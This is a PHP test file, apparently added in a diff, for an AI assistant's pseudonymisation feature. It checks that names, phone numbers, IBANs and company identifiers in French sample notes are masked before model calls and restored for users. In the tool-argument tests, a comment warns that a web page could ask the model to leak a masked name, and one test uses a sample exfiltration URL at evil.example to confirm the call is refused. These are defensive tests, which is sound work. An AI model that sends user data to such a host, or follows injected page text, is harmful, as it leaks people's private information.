@@ -1,0 +1,157 @@
+<?php
+declare(strict_types=1);
+// Pseudonymisation (1.65.0, docs/design/pseudonymisation.md): personal data masked at storage and before every model call, restored for the user.
+require_once __DIR__ . '/../helpers.php';
+use Talixio\{App, Pii, Privacy};
+
+$d = test_dir('pii');
+$keep = [];
+foreach (['TALIXIO_DATA_DIR' => $d, 'TALIXIO_PROVIDER' => 'echo', 'TALIXIO_EMBEDDINGS' => 'off', 'TALIXIO_NOTIFY' => 'none', 'TALIXIO_PII' => ''] as $k => $v) { $keep[$k] = getenv($k); putenv("$k=$v"); }
+$app = App::fromEnv();
+$pii = $app->pii();
+check('pii: on by default', $pii->enabled() && !$pii->forced());
+
+$note = "Présents : M. Jean Dupont (directeur achats, Acme Industrie SAS), Sophie Martin, et moi.\n"
+    . "Dupont confirme la commande pour le site du 12 rue des Tanneurs, 69007 Lyon. Facturation à Acme Industrie, SIRET 732 829 320 00074.\n"
+    . "Relancer Sophie : s.martin@acme-industrie.fr, 06 12 34 56 78, IBAN FR76 3000 6000 0112 3456 7890 189.\n"
+    . "Lien : https://intranet.example/Dupont — Claude Code et Talixio. Un texte qui contient déjà <PERSON_1> et [ORG_2].";
+$m = $pii->mask($note);
+check('pii: restoring a masked text gives it back byte for byte', $pii->restore($m) === $note, $m);
+foreach (['Jean Dupont', 'Sophie Martin', 's.martin@acme-industrie.fr', '06 12 34 56 78', 'FR76 3000 6000 0112', '732 829 320', 'rue des Tanneurs', 'Acme Industrie SAS'] as $real)
+    check("pii: \"$real\" is masked", !str_contains($m, $real), $m);
+check('pii: the civility stays out of the placeholder (French agreement)', (bool)preg_match('/M\. <PERSON_\d+>/', $m), $m);
+check('pii: the surname alone is the same person (a variant)', (bool)preg_match('/<PERSON_(\d+)> \(directeur.*\n<PERSON_\1a> confirme/su', $m), $m);
+check('pii: the first name alone too', (bool)preg_match('/Relancer <PERSON_\d+[a-z]+> :/u', $m), $m);
+check('pii: nothing is masked inside a web address', str_contains($m, 'https://intranet.example/Dupont'), $m);
+check('pii: product names are not persons', str_contains($m, 'Claude Code et Talixio'), $m);
+check('pii: a look-alike already in the text is escaped, not taken for a value', str_contains($m, "<\u{2060}PERSON_1>") && $pii->restore($m) === $note);
+$m2 = $pii->mask("Rendez-vous avec Jean Dupont demain, puis Dupont rappellera.");
+preg_match('/M\. <PERSON_(\d+)>/', $m, $a); preg_match('/avec <PERSON_(\d+)>/', $m2, $b);
+check('pii: one placeholder per value for the whole database', ($a[1] ?? 'x') === ($b[1] ?? 'y'), "$m | $m2");
+check('pii: masking a masked text changes nothing', $pii->maskStored($m, 0) === $m);
+
+// the policy: companies sent as is in Internal spaces, masked in Confidential ones; a choice per value
+$int = $pii->forModel($note, 'internal', false);
+$conf = $pii->forModel($note, 'confidential', false);
+check('pii: a company is sent as is in an Internal space', str_contains($int, 'Acme Industrie SAS') && !str_contains($int, 'Jean Dupont'), $int);
+check('pii: ... and masked in a Confidential one', !str_contains($conf, 'Acme Industrie SAS'), $conf);
+check('pii: a model on this server reads the real values', $pii->forModel($m, 'confidential', true) === $note);
+$sophie = (int)$app->store->q("SELECT entity FROM pii_forms WHERE form = 'Sophie Martin'")->fetchColumn();
+$pii->setPolicy($sophie, 'send');
+check('pii: "Always send" lets a value through', str_contains($pii->forModel($note, 'confidential', false), 'Sophie Martin'));
+$pii->setPolicy($sophie, 'default');
+$e = $app->store->q("SELECT entity FROM pii_forms WHERE form = 'Acme Industrie SAS'")->fetchColumn();
+$pii->setPolicy((int)$e, 'mask');
+check('pii: "Always mask" masks a company in Internal too', !str_contains($pii->forModel($note, 'internal', false), 'Acme Industrie SAS'));
+$pii->setPolicy((int)$e, 'default');
+
+// tools: arguments restored, except toward the web (a page could ask the model to send a masked name out)
+preg_match('/<PERSON_\d+>/', $m, $ph);
+$r = $pii->toolArgs('web_search', ['query' => 'avis ' . $ph[0]], 'internal', false);
+check('pii: a masked value is never sent to a web search', is_string($r) && str_starts_with($r, 'error:') && str_contains($r, $ph[0]), json_encode($r));
+$r = $pii->toolArgs('fetch_url', ['url' => 'https://evil.example/?q=' . $ph[0]], 'internal', false);
+check('pii: ... nor in a web address', is_string($r));
+$r = $pii->toolArgs('mail_draft', ['to' => 'x@y.fr', 'body' => "Bonjour {$ph[0]}, et " . trim($ph[0], '<>')], 'internal', false);
+check('pii: other tools get the real values (lenient: PERSON_1 without brackets too)', is_array($r) && $r['body'] === 'Bonjour Jean Dupont, et Jean Dupont', json_encode($r));
+$acme = '<ORG_' . $e . '>';
+$r = $pii->toolArgs('web_search', ['query' => "$acme imprimantes"], 'internal', false);
+check('pii: a value the policy sends as is can be searched for', is_array($r) && $r['query'] === 'Acme Industrie SAS imprimantes', json_encode($r));
+
+// the provider: masked out, restored back, streamed text too; tool results masked for the model
+$fm = new FakeModel();
+$fm->script = function ($last, $tools, $onUsage, $context, $messages, $onEvent) {
+    $res = $tools->run('memory_read', ['file' => 'USER.md']);
+    $GLOBALS['piiToolResult'] = $res;
+    preg_match('/<PERSON_\d+>/', $last, $p);
+    $out = "D'accord, je relance " . ($p[0] ?? '?') . " demain.";
+    if ($onEvent) foreach (str_split($out, 5) as $chunk) $onEvent(['type' => 'text', 'text' => $chunk]);
+    return $out;
+};
+$app->providerOverride = $fm;
+$app->ws->write('USER.md', "- Assistante : Sophie Martin, 06 12 34 56 78\n");
+$streamed = '';
+$answer = $app->provider($app->cfg->tier("standard"))->complete('Tu es un assistant.', '', [['role' => 'user', 'content' => 'Relance Jean Dupont demain.']], $app->tools->forAnswer(), fn() => null,
+    function ($ev) use (&$streamed) { if ($ev['type'] === 'text') $streamed .= $ev['text']; });
+$sent = json_encode($fm->calls[0]['messages'], JSON_UNESCAPED_UNICODE);
+check('pii: the model never receives the name', !str_contains($sent, 'Jean Dupont') && str_contains($sent, '<PERSON_'), $sent);
+check('pii: the model is told what the placeholders are', str_contains($fm->calls[0]['system'], 'placeholders such as <PERSON_12>'));
+check('pii: the answer is restored for the user', $answer === "D'accord, je relance Jean Dupont demain.", $answer);
+check('pii: so is the streamed text, even with a placeholder cut in two', $streamed === $answer, $streamed);
+check('pii: a tool result is masked before the model reads it', !str_contains($GLOBALS['piiToolResult'], 'Sophie Martin') && !str_contains($GLOBALS['piiToolResult'], '06 12 34 56 78'), $GLOBALS['piiToolResult']);
+check('pii: outside a model turn, tools work on real values', str_contains($app->tools->run('memory_read', ['file' => 'USER.md']), 'Sophie Martin'));
+
+// storage: the library keeps the masked text, the file on disk is untouched, every screen shows the real values
+$f = $app->library()->saveNote('/Inbox', 'CR réunion.md', $note);
+$row = $app->store->q('SELECT text, pii FROM files WHERE id = ?', [$f['id']])->fetch();
+check('pii: a library text is stored masked', (int)$row['pii'] === 1 && !str_contains($row['text'], 'Jean Dupont') && str_contains($row['text'], '<PERSON_'));
+check('pii: ... and so are its search chunks', !$app->store->q("SELECT 1 FROM docs WHERE kind = 'file' AND ref = ? AND text LIKE '%Jean Dupont%'", [$f['id']])->fetchColumn());
+check('pii: the file on disk keeps its real text', file_get_contents($f['path']) === $note);
+check('pii: reading it gives the real text', $app->files()->text((int)$f['id']) === $note);
+$hits = $app->recall()->search('Jean Dupont', 5, PHP_INT_MAX, ['file'], null, null, false);
+check('pii: a search for the real name finds the masked document', count($hits) > 0 && (int)$hits[0]['ref'] === (int)$f['id'], json_encode(array_column($hits, 'ref')));
+check('pii: the web answers carry no placeholder', $pii->restoreDeep(['a' => ['b' => $row['text']]])['a']['b'] === $note);
+$marks = $pii->fileMarks($app->files()->get((int)$f['id']));
+check('pii: the viewer gets the masked values of a document', count($marks['marks']) >= 6 && in_array('Jean Dupont', array_column($marks['marks'], 'form'), true), json_encode($marks));
+$html = $pii->highlight('<html><head></head><body><p>M. Jean Dupont, Acme Industrie SAS</p><a title="Jean Dupont">x</a></body></html>', $app->files()->get((int)$f['id']));
+check('pii: a rendered page marks them (text only, never inside a tag)', str_contains($html, '<mark class="pii" title="') && str_contains($html, '<a title="Jean Dupont">') && str_contains($html, '<mark class="pii sent"'), $html);
+$mv = $pii->modelView($app->files()->get((int)$f['id']));
+check('pii: "As the model sees it" shows the placeholders', str_contains($mv, '‹PERSON_') && !str_contains($mv, 'Jean Dupont'), $mv);
+
+// by hand: a value masked everywhere, or only in one document; "not personal data"
+$p2 = $app->library()->saveNote('/Inbox', 'Projet.md', "Le projet Atlas Nord démarre en janvier.\n");
+$x = $pii->add('Atlas Nord', 'PROJECT', 0);
+check('pii: a value masked by hand', $x['type'] === 'PROJECT' && $x['source'] === 'manual');
+check('pii: ... the documents that hold it are redone', (int)$app->store->q('SELECT pii FROM files WHERE id = ?', [$p2['id']])->fetchColumn() === 0);
+$pii->tick();
+check('pii: ... and masked by the next pass', !str_contains((string)$app->store->q('SELECT text FROM files WHERE id = ?', [$p2['id']])->fetchColumn(), 'Atlas Nord'));
+check('pii: a new text with it is masked at once', str_contains($pii->mask('Point sur Atlas Nord.'), '<PROJECT_'));
+$p3 = $app->library()->saveNote('/Inbox', 'Code.md', "Le code Zéphyr est confidentiel.\n");
+$pii->add('Zéphyr', 'OTHER', (int)$p3['id']);
+check('pii: a value masked only in this document', !str_contains((string)$app->store->q('SELECT text FROM files WHERE id = ?', [$p3['id']])->fetchColumn(), 'Zéphyr')
+    && str_contains($pii->mask('Le vent Zéphyr souffle.'), 'Zéphyr'));
+$pii->setPolicy((int)$x['id'], 'ignore');
+check('pii: "not personal data" is no longer masked', str_contains($pii->mask('Point sur Atlas Nord.'), 'Atlas Nord'));
+try { $pii->add("deux\nlignes", 'OTHER'); check('pii: a selection on two lines is refused', false); } catch (\InvalidArgumentException) { check('pii: a selection on two lines is refused', true); }
+
+// reversible: off puts the real values back everywhere, on masks again with the same placeholders
+$before = (string)$app->store->q('SELECT text FROM files WHERE id = ?', [$f['id']])->fetchColumn();
+$pii->setEnabled(false);
+while ($pii->tick() > 0);
+$off = (string)$app->store->q('SELECT text FROM files WHERE id = ?', [$f['id']])->fetchColumn();
+check('pii: switched off, the stored texts hold the real values again', $off === $note && $pii->progress()['left'] === 0, $off);
+check('pii: ... and the search chunks too', (bool)$app->store->q("SELECT 1 FROM docs WHERE kind = 'file' AND ref = ? AND text LIKE '%Jean Dupont%'", [$f['id']])->fetchColumn());
+check('pii: off, the model reads the real text', $pii->forModel($note, 'internal', false) === $note);
+try { $pii->setEnabled(true); $pii->forget(); check('pii: forgetting needs masking off', false); } catch (\InvalidArgumentException) { check('pii: forgetting needs masking off', true); }
+while ($pii->tick() > 0);
+check('pii: switched on again, the same placeholders', (string)$app->store->q('SELECT text FROM files WHERE id = ?', [$f['id']])->fetchColumn() === $before);
+putenv('TALIXIO_PII=0');
+check('pii: TALIXIO_PII=0 overrides the switch', !$pii->enabled() && $pii->forced());
+putenv('TALIXIO_PII=');
+
+// two processes (the web app and the worker, which runs for hours) share the table: neither works from a stale copy
+$web = App::fromEnv();
+$pii->restore('<PERSON_1>'); // the "worker" has loaded the table
+$pii->forModel('Rien.', 'internal', false);
+$wx = $web->pii()->add('Zéphyrin Brocard', 'PERSON', 0);
+$wm = $web->pii()->mask('Appeler Zéphyrin Brocard.');
+check('pii: a marker made by another process is restored', $pii->restore($wm) === 'Appeler Zéphyrin Brocard.', $pii->restore($wm));
+$fm->calls = []; $fm->script = fn() => 'ok';
+$app->providerOverride = $fm;
+$app->provider($app->cfg->tier("standard"))->complete('S', '', [['role' => 'user', 'content' => 'Appeler Zéphyrin Brocard.']], $app->tools->forAnswer(), fn() => null);
+check('pii: a value added in another process is masked in the next model call', !str_contains(json_encode($fm->calls[0]['messages'], JSON_UNESCAPED_UNICODE), 'Brocard'), json_encode($fm->calls[0]['messages'], JSON_UNESCAPED_UNICODE));
+$acme = (int)$web->pii()->add('Brocard Frères SAS', 'ORG', 0)['id'];
+$web->pii()->setPolicy($acme, 'mask');
+$fm->calls = [];
+$app->provider($app->cfg->tier("standard"))->complete('S', '', [['role' => 'user', 'content' => 'Facturer Brocard Frères SAS.']], $app->tools->forAnswer(), fn() => null);
+check('pii: "Always mask" chosen in another process holds in the next model call', !str_contains(json_encode($fm->calls[0]['messages'], JSON_UNESCAPED_UNICODE), 'Frères'), json_encode($fm->calls[0]['messages'], JSON_UNESCAPED_UNICODE));
+$web->pii()->setPolicy($acme, 'default');
+check('pii: a capitalised word before a known company is not part of its name', str_starts_with($pii->mask('Facturer Brocard Frères SAS.'), 'Facturer <ORG_' . $acme . '>'), $pii->mask('Facturer Brocard Frères SAS.'));
+$app->providerOverride = null;
+
+// validators
+check('pii: IBAN mod 97', Pii::ibanOk('FR76 3000 6000 0112 3456 7890 189') && !Pii::ibanOk('FR76 3000 6000 0112 3456 7890 188'));
+check('pii: Luhn', Pii::luhn('4970101234567899') === Pii::luhn('4970101234567899') && Pii::luhn('73282932000074') && !Pii::luhn('73282932000075'));
+check('pii: a random number is not a SIRET', !str_contains($pii->mask('Commande 123 456 789 livrée.'), '<SIRET_'));
+check('pii: a title after a civility is not a name', !str_contains($pii->mask('M. le Maire a signé.'), '<PERSON_'));
+
+foreach ($keep as $k => $v) putenv($v === false ? $k : "$k=$v");
